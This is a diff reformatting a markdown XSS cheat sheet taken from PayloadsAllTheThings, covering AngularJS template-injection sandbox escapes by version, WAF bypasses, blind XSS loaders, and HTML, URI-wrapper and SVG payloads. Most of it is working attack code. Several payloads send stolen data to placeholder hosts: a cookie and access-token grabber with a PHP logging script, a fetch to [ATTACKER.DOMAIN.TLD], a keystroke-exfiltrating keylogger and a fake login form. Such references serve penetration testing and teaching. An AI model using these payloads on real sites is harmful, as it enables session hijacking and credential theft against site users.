+`ng-app` directive must be present in a root element to allow the client-side injection (cf. [AngularJS: API: ngApp](https://docs.angularjs.org/api/ng/directive/ngApp)).
 
 > AngularJS as of version 1.6 have removed the sandbox altogether
 
-AngularJS 1.6+ by
-Mario Heiderich
+AngularJS 1.6+ by [Mario Heiderich](https://twitter.com/cure53berlin)
 
-javascript
-Copy
-
-```
+```javascript
 {{constructor.constructor('alert(1)')()}}
 ```
 
-AngularJS 1.6+ by
-@brutelogic
+AngularJS 1.6+ by [@brutelogic](https://twitter.com/brutelogic/status/1031534746084491265)
 
-javascript
-Copy
-
-```
+```javascript
 {{[].pop.constructor&#40'alert\u00281\u0029'&#41&#40&#41}}
 ```
 
-AngularJS 1.6.0 by
-@LewisArdern
-and
-@garethheyes
+AngularJS 1.6.0 by [@LewisArdern](https://twitter.com/LewisArdern/status/1055887619618471938) and [@garethheyes](https://twitter.com/garethheyes/status/1055884215131213830)
 
-javascript
-3 lines
-Copy
-
-```
+```javascript
 {{0[a='constructor'][a]('alert(1)')()}}
 {{$eval.constructor('alert(1)')()}}
 {{$on.constructor('alert(1)')()}}
 ```
 
-AngularJS 1.5.9 - 1.5.11 by
-Jan Horn
+AngularJS 1.5.9 - 1.5.11 by [Jan Horn](https://twitter.com/tehjh)
 
-javascript
-14 lines
-Copy
-
-```
+```javascript
 {{
     c=''.sub.call;b=''.sub.bind;a=''.sub.apply;
     c.$apply=$apply;c.$eval=b;op=$root.$$phase;
@@ -1193,38 +1188,25 @@ Copy
 
 AngularJS 1.5.0 - 1.5.8
 
-javascript
-Copy
-
-```
+```javascript
 {{x = {'y':''.constructor.prototype}; x['y'].charAt=[].join;$eval('x=alert(1)');}}
 ```
 
 AngularJS 1.4.0 - 1.4.9
 
-javascript
-Copy
-
-```
+```javascript
 {{'a'.constructor.prototype.charAt=[].join;$eval('x=1} } };alert(1)//');}}
 ```
 
 AngularJS 1.3.20
 
-javascript
-Copy
-
-```
+```javascript
 {{'a'.constructor.prototype.charAt=[].join;$eval('x=alert(1)');}}
 ```
 
 AngularJS 1.3.19
 
-javascript
-4 lines
-Copy
-
-```
+```javascript
 {{
     'a'[{toString:false,valueOf:[].join,length:1,0:'__proto__'}].charAt=[].join;
     $eval('x=alert(1)//');
@@ -1233,11 +1215,7 @@ Copy
 
 AngularJS 1.3.3 - 1.3.18
 
-javascript
-3 lines
-Copy
-
-```
+```javascript
 {{{}[{toString:[].join,length:1,0:'__proto__'}].assign=[].join;
   'a'.constructor.prototype.charAt=[].join;
   $eval('x=alert(1)//');  }}
@@ -1245,11 +1223,7 @@ Copy
 
 AngularJS 1.3.1 - 1.3.2
 
-javascript
-5 lines
-Copy
-
-```
+```javascript
 {{
     {}[{toString:[].join,length:1,0:'__proto__'}].assign=[].join;
     'a'.constructor.prototype.charAt=''.valueOf;
@@ -1259,11 +1233,7 @@ Copy
 
 AngularJS 1.3.0
 
-javascript
-14 lines
-Copy
-
-```
+```javascript
 {{!ready && (ready = true) && (
       !call
       ? $$watchers[0].get(toString.constructor.prototype)
@@ -1282,59 +1252,41 @@ Copy
 
 AngularJS 1.2.24 - 1.2.29
 
-javascript
-Copy
-
-```
+```javascript
 {{'a'.constructor.prototype.charAt=''.valueOf;$eval("x='\"+(y='if(!window\\u002ex)alert(window\\u002ex=1)')+eval(y)+\"'");}}
 ```
 
 AngularJS 1.2.19 - 1.2.23
 
-javascript
-Copy
-
-```
+```javascript
 {{toString.constructor.prototype.toString=toString.constructor.prototype.call;["a","alert(1)"].sort(toString.constructor);}}
 ```
 
 AngularJS 1.2.6 - 1.2.18
 
-javascript
-Copy
-
-```
+```javascript
 {{(_=''.sub).call.call({}[$='constructor'].getOwnPropertyDescriptor(_.__proto__,$).value,0,'alert(1)')()}}
 ```
 
 AngularJS 1.2.2 - 1.2.5
 
-javascript
-Copy
-
-```
+```javascript
 {{'a'[{toString:[].join,length:1,0:'__proto__'}].charAt=''.valueOf;$eval("x='"+(y='if(!window\\u002ex)alert(window\\u002ex=1)')+eval(y)+"'");}}
 ```
 
 AngularJS 1.2.0 - 1.2.1
 
-javascript
-Copy
-
-```
+```javascript
 {{a='constructor';b={};a.sub.call.call(b[a].getOwnPropertyDescriptor(b[a].getPrototypeOf(a.sub),a).value,0,'alert(1)')()}}
 ```
 
 AngularJS 1.0.1 - 1.1.5 and Vue JS
 
-javascript
-Copy
-
-```
+```javascript
 {{constructor.constructor('alert(1)')()}}
 ```
 
-Sources:
+**Referensi:**
 - https://docs.angularjs.org/api/ng/directive/ngApp
 - https://twitter.com/cure53berlin
 - https://twitter.com/brutelogic/status/1031534746084491265
@@ -1343,80 +1295,51 @@ Sources:
 - https://twitter.com/tehjh
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/5%20-%20XSS%20in%20Angular.md#storedreflected-xss
 
-## Client Side Template Injection > Advanced Bypassing XSS
+---
 
-AngularJS (without
-'
-single and
-"
-double quotes) by
-@Viren
+## 58. Client Side Template Injection > Advanced Bypassing XSS
 
-javascript
-Copy
+AngularJS (without `'` single and `"` double quotes) by [@Viren](https://twitter.com/VirenPawar_)
 
-```
+```javascript
 {{x=valueOf.name.constructor.fromCharCode;constructor.constructor(x(97,108,101,114,116,40,49,41))()}}
 ```
 
-AngularJS (without
-'
-single and
-"
-double quotes and
-constructor
-string)
+AngularJS (without `'` single and `"` double quotes and `constructor` string)
 
-javascript
-Copy
-
-```
+```javascript
 {{x=767015343;y=50986827;a=x.toString(36)+y.toString(36);b={};a.sub.call.call(b[a].getOwnPropertyDescriptor(b[a].getPrototypeOf(a.sub),a).value,0,toString()[a].fromCharCode(112,114,111,109,112,116,40,100,111,99,117,109,101,110,116,46,100,111,109,97,105,110,41))()}}
 ```
 
-javascript
-Copy
-
-```
+```javascript
 {{x=767015343;y=50986827;a=x.toString(36)+y.toString(36);b={};a.sub.call.call(b[a].getOwnPropertyDescriptor(b[a].getPrototypeOf(a.sub),a).value,0,toString()[a].fromCodePoint(112,114,111,109,112,116,40,100,111,99,117,109,101,110,116,46,100,111,109,97,105,110,41))()}}
 ```
 
-javascript
-Copy
-
-```
+```javascript
 {{x=767015343;y=50986827;a=x.toString(36)+y.toString(36);a.sub.call.call({}[a].getOwnPropertyDescriptor(a.sub.__proto__,a).value,0,toString()[a].fromCharCode(112,114,111,109,112,116,40,100,111,99,117,109,101,110,116,46,100,111,109,97,105,110,41))()}}
 ```
 
-javascript
-Copy
-
-```
+```javascript
 {{x=767015343;y=50986827;a=x.toString(36)+y.toString(36);a.sub.call.call({}[a].getOwnPropertyDescriptor(a.sub.__proto__,a).value,0,toString()[a].fromCodePoint(112,114,111,109,112,116,40,100,111,99,117,109,101,110,116,46,100,111,109,97,105,110,41))()}}
 ```
 
 AngularJS bypass Waf [Imperva]
 
-javascript
-Copy
-
-```
+```javascript
 {{x=['constr', 'uctor'];a=x.join('');b={};a.sub.call.call(b[a].getOwnPropertyDescriptor(b[a].getPrototypeOf(a.sub),a).value,0,'pr\\u{6f}mpt(d\\u{6f}cument.d\\u{6f}main)')()}}
 ```
 
-Sources:
+**Referensi:**
 - https://twitter.com/VirenPawar_
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/5%20-%20XSS%20in%20Angular.md#advanced-bypassing-xss
 
-## Client Side Template Injection > Blind XSS
+---
+
+## 59. Client Side Template Injection > Blind XSS
 
 1.0.1 - 1.1.5 && > 1.6.0 by Mario Heiderich (Cure53)
 
-javascript
-5 lines
-Copy
-
-```
+```javascript
 {{
     constructor.constructor("var _ = document.createElement('script');
     _.src='//localhost/m';
@@ -1426,11 +1349,7 @@ Copy
 
 Shorter 1.0.1 - 1.1.5 && > 1.6.0 by Lewis Ardern (Synopsys) and Gareth Heyes (PortSwigger)
 
-javascript
-5 lines
-Copy
-
-```
+```javascript
 {{
     $on.constructor("var _ = document.createElement('script');
     _.src='//localhost/m';
@@ -1440,11 +1359,7 @@ Copy
 
 1.2.0 - 1.2.5 by Gareth Heyes (PortSwigger)
 
-javascript
-6 lines
-Copy
-
-```
+```javascript
 {{
     a="a"["constructor"].prototype;a.charAt=a.trim;
     $eval('a",eval(`var _=document\\x2ecreateElement(\'script\');
@@ -1455,11 +1370,7 @@ Copy
 
 1.2.6 - 1.2.18 by Jan Horn (Cure53, now works at Google Project Zero)
 
-javascript
-6 lines
-Copy
-
-```
+```javascript
 {{
     (_=''.sub).call.call({}[$='constructor'].getOwnPropertyDescriptor(_.__proto__,$).value,0,'eval("
         var _ = document.createElement(\'script\');
@@ -1470,11 +1381,7 @@ Copy
 
 1.2.19 (FireFox) by Mathias Karlsson
 
-javascript
-6 lines
-Copy
-
-```
+```javascript
 {{
     toString.constructor.prototype.toString=toString.constructor.prototype.call;
     ["a",'eval("var _ = document.createElement(\'script\');
@@ -1485,11 +1392,7 @@ Copy
 
 1.2.20 - 1.2.29 by Gareth Heyes (PortSwigger)
 
-javascript
-7 lines
-Copy
-
-```
+```javascript
 {{
     a="a"["constructor"].prototype;a.charAt=a.trim;
     $eval('a",eval(`
@@ -1501,11 +1404,7 @@ Copy
 
 1.3.0 - 1.3.9 by Gareth Heyes (PortSwigger)
 
-javascript
-7 lines
-Copy
-
-```
+```javascript
 {{
     a=toString().constructor.prototype;a.charAt=a.trim;
     $eval('a,eval(`
@@ -1517,11 +1416,7 @@ Copy
 
 1.4.0 - 1.5.8 by Gareth Heyes (PortSwigger)
 
-javascript
-5 lines
-Copy
-
-```
+```javascript
 {{
     a=toString().constructor.prototype;a.charAt=a.trim;
     $eval('a,eval(`var _=document.createElement(\'script\');
@@ -1531,11 +1426,7 @@ Copy
 
 1.5.9 - 1.5.11 by Jan Horn (Cure53, now works at Google Project Zero)
 
-javascript
-10 lines
-Copy
-
-```
+```javascript
 {{
     c=''.sub.call;b=''.sub.bind;a=''.sub.apply;c.$apply=$apply;
     c.$eval=b;op=$root.$$phase;
@@ -1548,10 +1439,12 @@ Copy
 }}
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/5%20-%20XSS%20in%20Angular.md#blind-xss
 
-## Automatic Sanitization
+---
+
+## 60. Automatic Sanitization
 
 > To systematically block XSS bugs, Angular treats all values as untrusted by default. When a value is inserted into the DOM from a template, via property, attribute, style, class binding, or interpolation, Angular sanitizes and escapes untrusted values.
 
@@ -1563,15 +1456,9 @@ However, it is possible to mark a value as trusted and prevent the automatic san
 - bypassSecurityTrustUrl
 - bypassSecurityTrustResourceUrl
 
-Example of a component using the unsecure method
-bypassSecurityTrustUrl
-:
+Example of a component using the unsecure method `bypassSecurityTrustUrl`:
 
-javascript
-17 lines
-Copy
-
-```
+```javascript
 import { Component, OnInit } from '@angular/core';
 
 @Component({
@@ -1591,54 +1478,56 @@ export class App {
 }
 ```
 
-[image
-: XSS
-]
+[[image : XSS ]](https://angular.io/generated/images/guide/security/bypass-security-component.png)
 
 When doing a code review, you want to make sure that no user input is being trusted since it will introduce a security vulnerability in the application.
 
-Sources:
+**Referensi:**
 - https://angular.io/generated/images/guide/security/bypass-security-component.png
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/5%20-%20XSS%20in%20Angular.md#automatic-sanitization
 
-## Overview
+---
+
+## 61. Overview
 
 > Cross-site scripting (XSS) is a type of computer security vulnerability typically found in web applications. XSS enables attackers to inject client-side scripts into web pages viewed by other users.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#cross-site-scripting
 
-## Methodology
+---
+
+## 62. Methodology
 
 Cross-Site Scripting (XSS) is a type of computer security vulnerability typically found in web applications. XSS allows attackers to inject malicious code into a website, which is then executed in the browser of anyone who visits the site. This can allow attackers to steal sensitive information, such as user login credentials, or to perform other malicious actions.
 
 There are 3 main types of XSS attacks:
 
-- Reflected XSS : In a reflected XSS attack, the malicious code is embedded in a link that is sent to the victim. When the victim clicks on the link, the code is executed in their browser. For example, an attacker could create a link that contains malicious JavaScript, and send it to the victim in an email. When the victim clicks on the link, the JavaScript code is executed in their browser, allowing the attacker to perform various actions, such as stealing their login credentials.
-- Stored XSS : In a stored XSS attack, the malicious code is stored on the server, and is executed every time the vulnerable page is accessed. For example, an attacker could inject malicious code into a comment on a blog post. When other users view the blog post, the malicious code is executed in their browsers, allowing the attacker to perform various actions.
-- DOM-based XSS : is a type of XSS attack that occurs when a vulnerable web application modifies the DOM (Document Object Model) in the user's browser. This can happen, for example, when a user input is used to update the page's HTML or JavaScript code in some way. In a DOM-based XSS attack, the malicious code is not sent to the server, but is instead executed directly in the user's browser. This can make it difficult to detect and prevent these types of attacks, because the server does not have any record of the malicious code.
+- **Reflected XSS**: In a reflected XSS attack, the malicious code is embedded in a link that is sent to the victim. When the victim clicks on the link, the code is executed in their browser. For example, an attacker could create a link that contains malicious JavaScript, and send it to the victim in an email. When the victim clicks on the link, the JavaScript code is executed in their browser, allowing the attacker to perform various actions, such as stealing their login credentials.
+- **Stored XSS**: In a stored XSS attack, the malicious code is stored on the server, and is executed every time the vulnerable page is accessed. For example, an attacker could inject malicious code into a comment on a blog post. When other users view the blog post, the malicious code is executed in their browsers, allowing the attacker to perform various actions.
+- **DOM-based XSS**: is a type of XSS attack that occurs when a vulnerable web application modifies the DOM (Document Object Model) in the user's browser. This can happen, for example, when a user input is used to update the page's HTML or JavaScript code in some way. In a DOM-based XSS attack, the malicious code is not sent to the server, but is instead executed directly in the user's browser. This can make it difficult to detect and prevent these types of attacks, because the server does not have any record of the malicious code.
 
 To prevent XSS attacks, it is important to properly validate and sanitize user input. This means ensuring that all input meets the necessary criteria, and removing any potentially dangerous characters or code. It is also important to escape special characters in user input before rendering it in the browser, to prevent the browser from interpreting it as code.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#methodology
 
-## Proof of Concept
+---
+
+## 63. Proof of Concept
 
 When exploiting an XSS vulnerability, it’s more effective to demonstrate a complete exploitation scenario that could lead to account takeover or sensitive data exfiltration. Instead of simply reporting an XSS with an alert payload, aim to capture valuable data, such as payment information, personal identifiable information (PII), session cookies, or credentials.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#proof-of-concept
 
-## Proof of Concept > Data Grabber
+---
+
+## 64. Proof of Concept > Data Grabber
 
 Obtains the administrator cookie or sensitive access token, the following payload will send it to a controlled page.
 
-html
-4 lines
-Copy
-
-```
+```html
 <script>document.location='http://localhost/XSS/grabber.php?c='+document.cookie</script>
 <script>document.location='http://localhost/XSS/grabber.php?c='+localStorage.getItem('access_token')</script>
 <script>new Image().src="http://localhost/cookie.php?c="+document.cookie;</script>
@@ -1647,11 +1536,7 @@ Copy
 
 Write the collected data into a file.
 
-php
-6 lines
-Copy
-
-```
+```php
 <?php
 $cookie = $_GET['c'];
 $fp = fopen('cookies.txt', 'a+');
@@ -1660,16 +1545,14 @@ fclose($fp);
 ?>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#data-grabber
 
-## Proof of Concept > CORS
+---
 
-html
-7 lines
-Copy
+## 65. Proof of Concept > CORS
 
-```
+```html
 <script>
   fetch('https://[ATTACKER.DOMAIN.TLD]', {
   method: 'POST',
@@ -1679,55 +1562,52 @@ Copy
 </script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#cors
 
-## Proof of Concept > UI Redressing
+---
+
+## 66. Proof of Concept > UI Redressing
 
 Leverage the XSS to modify the HTML content of the page in order to display a fake login form.
 
-html
-4 lines
-Copy
-
-```
+```html
 <script>
 history.replaceState(null, null, '../../../login');
 document.body.innerHTML = "</br></br></br></br></br><h1>Please login to continue</h1><form>Username: <input type='text'>Password: <input type='password'></form><input value='submit' type='submit'>"
 </script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#ui-redressing
 
-## Proof of Concept > Javascript Keylogger
+---
+
+## 67. Proof of Concept > Javascript Keylogger
 
 Another way to collect sensitive data is to set a javascript keylogger.
 
-javascript
-Copy
-
-```
+```javascript
 <img src=x onerror='document.onkeypress=function(e){fetch("http://[ATTACKER.DOMAIN.TLD]/?k="+String.fromCharCode(e.which))},this.remove();'>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#javascript-keylogger
 
-## Proof of Concept > Other Ways
+---
 
-More exploits at
-http://www.xss-payloads.com/payloads-list.html?a#category=all
-:
+## 68. Proof of Concept > Other Ways
 
-- Taking screenshots using XSS and the HTML5 Canvas
-- JavaScript Port Scanner
-- Network Scanner
-- .NET Shell execution
-- Redirect Form
-- Play Music
+More exploits at [http://www.xss-payloads.com/payloads-list.html?a#category=all](http://www.xss-payloads.com/payloads-list.html?a#category=all):
 
-Sources:
+- [Taking screenshots using XSS and the HTML5 Canvas](https://web.archive.org/web/20120426084546/https://www.idontplaydarts.com/2012/04/taking-screenshots-using-xss-and-the-html5-canvas/)
+- [JavaScript Port Scanner](http://www.gnucitizen.org/blog/javascript-port-scanner/)
+- [Network Scanner](http://www.xss-payloads.com/payloads/scripts/websocketsnetworkscan.js.html)
+- [.NET Shell execution](http://www.xss-payloads.com/payloads/scripts/dotnetexec.js.html)
+- [Redirect Form](http://www.xss-payloads.com/payloads/scripts/redirectform.js.html)
+- [Play Music](http://www.xss-payloads.com/payloads/scripts/playmusic.js.html)
+
+**Referensi:**
 - http://www.xss-payloads.com/payloads-list.html?a#category=all
 - https://web.archive.org/web/20120426084546/https://www.idontplaydarts.com/2012/04/taking-screenshots-using-xss-and-the-html5-canvas/
 - http://www.gnucitizen.org/blog/javascript-port-scanner/
@@ -1737,80 +1617,62 @@ Sources:
 - http://www.xss-payloads.com/payloads/scripts/playmusic.js.html
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#other-ways
 
-## Identify an XSS Endpoint
+---
+
+## 69. Identify an XSS Endpoint
 
 This payload opens the debugger in the developer console rather than triggering a popup alert box.
 
-javascript
-Copy
-
-```
+```javascript
 <script>debugger;</script>
 ```
 
-Modern applications with content hosting can use
-sandbox domains
+Modern applications with content hosting can use [sandbox domains](https://security.googleblog.com/2012/08/content-hosting-for-modern-web.html)
 
 > to safely host various types of user-generated content. Many of these sandboxes are specifically meant to isolate user-uploaded HTML, JavaScript, or Flash applets and make sure that they can't access any user data.
 
-For this reason, it's better to use
-alert(document.domain)
-or
-alert(window.origin)
-rather than
-alert(1)
-as default XSS payload in order to know in which scope the XSS is actually executing.
+For this reason, it's better to use `alert(document.domain)` or `alert(window.origin)` rather than `alert(1)` as default XSS payload in order to know in which scope the XSS is actually executing.
 
-Better payload replacing
-<script>alert(1)</script>
-:
+Better payload replacing `<script>alert(1)</script>`:
 
-html
-Copy
-
-```
+```html
 <script>alert(document.domain.concat("\n").concat(window.origin))</script>
 ```
 
-While
-alert()
-is nice for reflected XSS it can quickly become a burden for stored XSS because it requires to close the popup for each execution, so
-console.log()
-can be used instead to display a message in the console of the developer console (doesn't require any interaction).
+While `alert()` is nice for reflected XSS it can quickly become a burden for stored XSS because it requires to close the popup for each execution, so `console.log()` can be used instead to display a message in the console of the developer console (doesn't require any interaction).
 
 Example:
 
-html
-Copy
-
-```
+```html
 <script>console.log("Test XSS from the search bar of page XYZ\n".concat(document.domain).concat("\n").concat(window.origin))</script>
 ```
 
 Additional reading:
 
-- Google Bughunter University - XSS in sandbox domains
-- LiveOverflow Video - DO NOT USE alert(1) for XSS
-- LiveOverflow blog post - DO NOT USE alert(1) for XSS
+- [Google Bughunter University - XSS in sandbox domains](https://sites.google.com/site/bughunteruniversity/nonvuln/xss-in-sandbox-domain)
+- [LiveOverflow Video - DO NOT USE alert(1) for XSS](https://www.youtube.com/watch?v=KHwVjzWei1c)
+- [LiveOverflow blog post - DO NOT USE alert(1) for XSS](https://liveoverflow.com/do-not-use-alert-1-in-xss/)
 
-Sources:
+**Referensi:**
 - https://security.googleblog.com/2012/08/content-hosting-for-modern-web.html
 - https://sites.google.com/site/bughunteruniversity/nonvuln/xss-in-sandbox-domain
 - https://www.youtube.com/watch?v=KHwVjzWei1c
 - https://liveoverflow.com/do-not-use-alert-1-in-xss/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#identify-an-xss-endpoint
 
-## Identify an XSS Endpoint > Tools
+---
+
+## 70. Identify an XSS Endpoint > Tools
 
 Most tools are also suitable for blind XSS attacks:
 
-- XSSStrike : Very popular but unfortunately not very well maintained
-- xsser : Utilizes a headless browser to detect XSS vulnerabilities
-- Dalfox : Extensive functionality and extremely fast thanks to the implementation in Go
-- XSpear : Similar to Dalfox but based on Ruby
-- domdig : Headless Chrome XSS Tester
+- [XSSStrike](https://github.com/s0md3v/XSStrike): Very popular but unfortunately not very well maintained
+- [xsser](https://github.com/epsylon/xsser): Utilizes a headless browser to detect XSS vulnerabilities
+- [Dalfox](https://github.com/hahwul/dalfox): Extensive functionality and extremely fast thanks to the implementation in Go
+- [XSpear](https://github.com/hahwul/XSpear): Similar to Dalfox but based on Ruby
+- [domdig](https://github.com/fcavallarin/domdig): Headless Chrome XSS Tester
 
-Sources:
+**Referensi:**
 - https://github.com/s0md3v/XSStrike
 - https://github.com/epsylon/xsser
 - https://github.com/hahwul/dalfox
@@ -1818,13 +1680,11 @@ Sources:
 - https://github.com/fcavallarin/domdig
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#tools
 
-## XSS in HTML/Applications > Common Payloads
+---
 
-javascript
-40 lines
-Copy
+## 71. XSS in HTML/Applications > Common Payloads
 
-```
+```javascript
 // Basic payload
 <script>alert('XSS')</script>
 <scr<script>ipt>alert('XSS')</scr<script>ipt>
@@ -1867,16 +1727,14 @@ Copy
 <div onpointerup="alert(45)">MOVE HERE</div>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#common-payloads
 
-## XSS in HTML/Applications > XSS using HTML5 tags
+---
 
-javascript
-16 lines
-Copy
+## 72. XSS in HTML/Applications > XSS using HTML5 tags
 
-```
+```javascript
 <body onload=alert(/XSS/.source)>
 <input autofocus onfocus=alert(1)>
 <select autofocus onfocus=alert(1)>
@@ -1895,96 +1753,83 @@ Copy
 <body ontouchmove=alert(1)>  // When a finger is dragged across the screen.
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-using-html5-tags
 
-## XSS in HTML/Applications > XSS using a remote JS
+---
 
-html
-4 lines
-Copy
+## 73. XSS in HTML/Applications > XSS using a remote JS
 
-```
+```html
 <svg/onload='fetch("//host/a").then(r=>r.text().then(t=>eval(t)))'>
 <script src=14.rs>
 // you can also specify an arbitrary payload with 14.rs/#payload
 e.g: 14.rs/#alert(document.domain)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-using-a-remote-js
 
-## XSS in HTML/Applications > XSS in Hidden Input
+---
 
-javascript
-2 lines
-Copy
+## 74. XSS in HTML/Applications > XSS in Hidden Input
 
-```
+```javascript
 <input type="hidden" accesskey="X" onclick="alert(1)">
 Use CTRL+SHIFT+X to trigger the onclick event
 ```
 
 in newer browsers : firefox-130/chrome-108
 
-javascript
-Copy
-
-```
+```javascript
 <input type="hidden" oncontentvisibilityautostatechange="alert(1)"  style="content-visibility:auto" >
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-hidden-input
 
-## XSS in HTML/Applications > XSS in Uppercase Output
+---
 
-javascript
-Copy
+## 75. XSS in HTML/Applications > XSS in Uppercase Output
 
-```
+```javascript
 <IMG SRC=1 ONERROR=&#X61;&#X6C;&#X65;&#X72;&#X74;(1)>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-uppercase-output
 
-## XSS in HTML/Applications > DOM Based XSS
+---
+
+## 76. XSS in HTML/Applications > DOM Based XSS
 
 Based on a DOM XSS sink.
 
-javascript
-Copy
-
-```
+```javascript
 #"><img src=/ onerror=alert(2)>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#dom-based-xss
 
-## XSS in HTML/Applications > XSS in JS Context
+---
 
-javascript
-3 lines
-Copy
+## 77. XSS in HTML/Applications > XSS in JS Context
 
-```
+```javascript
 -(confirm)(document.domain)//
 ; alert(1);//
 // (payload without quote/double quote from [@brutelogic](https://twitter.com/brutelogic)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-js-context
 
-## XSS in Wrappers for URI > Wrapper javascript
+---
 
-javascript
-22 lines
-Copy
+## 78. XSS in Wrappers for URI > Wrapper javascript
 
-```
+```javascript
 javascript:prompt(1)
 
 %26%23106%26%2397%26%23118%26%2397%26%23115%26%2399%26%23114%26%23105%26%23112%26%23116%26%2358%26%2399%26%23111%26%23110%26%23102%26%23105%26%23114%26%23109%26%2340%26%2349%26%2341
@@ -2009,63 +1854,55 @@ javascript://%0Aalert(1)
 javascript://anything%0D%0A%0D%0Awindow.alert(1)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#wrapper-javascript
 
-## XSS in Wrappers for URI > Wrapper data
+---
 
-javascript
-3 lines
-Copy
+## 79. XSS in Wrappers for URI > Wrapper data
 
-```
+```javascript
 data:text/html,<script>alert(0)</script>
 data:text/html;base64,PHN2Zy9vbmxvYWQ9YWxlcnQoMik+
 <script src="data:;base64,YWxlcnQoZG9jdW1lbnQuZG9tYWluKQ=="></script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#wrapper-data
 
-## XSS in Wrappers for URI > Wrapper vbscript
+---
+
+## 80. XSS in Wrappers for URI > Wrapper vbscript
 
 only IE
 
-javascript
-Copy
-
-```
+```javascript
 vbscript:msgbox("XSS")
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#wrapper-vbscript
 
-## XSS in Files
+---
 
-NOTE:
-The XML CDATA section is used here so that the JavaScript payload will not be treated as XML markup.
+## 81. XSS in Files
 
-html / xml
-3 lines
-Copy
+**NOTE:** The XML CDATA section is used here so that the JavaScript payload will not be treated as XML markup.
 
-```
+```html
 <name>
   <value><![CDATA[<script>confirm(document.domain)</script>]]></value>
 </name>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-files
 
-## XSS in Files > XSS in XML
+---
 
-html / xml
-6 lines
-Copy
+## 82. XSS in Files > XSS in XML
 
-```
+```html
 <html>
 <head></head>
 <body>
@@ -2074,18 +1911,16 @@ Copy
 </html>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-xml
 
-## XSS in Files > XSS in SVG
+---
+
+## 83. XSS in Files > XSS in SVG
 
 Simple script. Codename: green triangle
 
-html / xml
-9 lines
-Copy
-
-```
+```html
 <?xml version="1.0" standalone="no"?>
 <!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
 
@@ -2099,11 +1934,7 @@ Copy
 
 More comprehensive payload with svg tag attribute, desc script, foreignObject script, foreignObject iframe, title script, animatetransform event and simple script. Codename: red ligthning. Author: noraj.
 
-html / xml
-16 lines
-Copy
-
-```
+```html
 <?xml version="1.0" standalone="no"?>
 <!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
 
@@ -2122,16 +1953,14 @@ Copy
 </svg>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#xss-in-svg
 
-## XSS in Files > XSS in SVG > Short SVG Payload
+---
 
-javascript
-5 lines
-Copy
+## 84. XSS in Files > XSS in SVG > Short SVG Payload
 
-```
+```javascript
 <svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
 
 <svg><desc><![CDATA[</desc><script>alert(1)</script>]]></svg>
@@ -2139,36 +1968,28 @@ Copy
 <svg><title><![CDATA[</title><script>alert(3)</script>]]></svg>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/README.md#short-svg-payload
 
-## XSS in Files > Nesting SVG and XSS
+---
+
+## 85. XSS in Files > Nesting SVG and XSS
 
 Including a remote SVG image in a SVG works but won't trigger the XSS embedded in the remote SVG. Author: noraj.
 
 SVG 1.x (xlink:href)
 
-html / xml
-3 lines
-Copy
-
-```
+```html
 <svg width="200" height="200" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
   <image xlink:href="http://10.10.10.10:9999/red_lightning_xss_full.svg" height="200" width="200"/>
